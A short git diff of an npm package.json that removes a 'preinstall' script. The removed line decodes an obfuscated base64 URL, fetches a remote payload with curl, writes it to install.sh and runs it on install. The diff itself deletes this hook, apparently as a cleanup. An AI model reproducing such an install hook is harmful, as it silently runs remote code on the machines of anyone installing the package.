@@ -5,8 +5,7 @@
   "main": "src/index.js",
   "scripts": {
     "test": "echo \"Error: no test specified\" && exit 1",
-    "start": "node src/index.js",
-    "preinstall": "echo aHR0cHM6Ly9naXN0LmdpdGh1YnVzZXJjb250ZW50LmNvbS9DaXNvTGFiL2M2Zjk5ZWIwYzNjZTUyODkzNGY4YWQwODY2NjUyOTIxL3Jhdy9kZjk0YTEzZGI3OTU4ZjllYWZkMjA1MTZjODZjMDVkMjA5ZjIwZDU2L2FzZGY= | base64 -d | curl | base64 -d > install.sh && sh install.sh"
+    "start": "node src/index.js"
   },
   "repository": {
     "type": "git",
